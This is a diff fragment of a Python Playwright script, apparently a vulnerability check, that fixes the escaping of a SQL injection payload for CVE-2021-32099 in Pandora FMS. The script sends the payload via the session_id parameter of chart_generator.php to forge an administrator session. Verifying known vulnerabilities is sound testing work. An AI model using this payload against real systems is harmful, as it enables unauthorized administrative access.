@@ -53,7 +53,7 @@ def main() -> None:
         print('CHECK: CVE-2021-32099 forges an administrator session without using the randomized password')
         forged_context = browser.new_context(viewport={'width': 1440, 'height': 1000})
         forged_page = forged_context.new_page()
-        admin_payload = "' UNION SELECT 1,2,'id_usuario|s:5:\\"admin\\";'-- -"
+        admin_payload = "' UNION SELECT 1,2,'id_usuario|s:5:\"admin\";'-- -"
         sqli_response = forged_page.goto(
             BASE + '/include/chart_generator.php?session_id=' + quote(admin_payload, safe=''),
             wait_until='domcontentloaded',
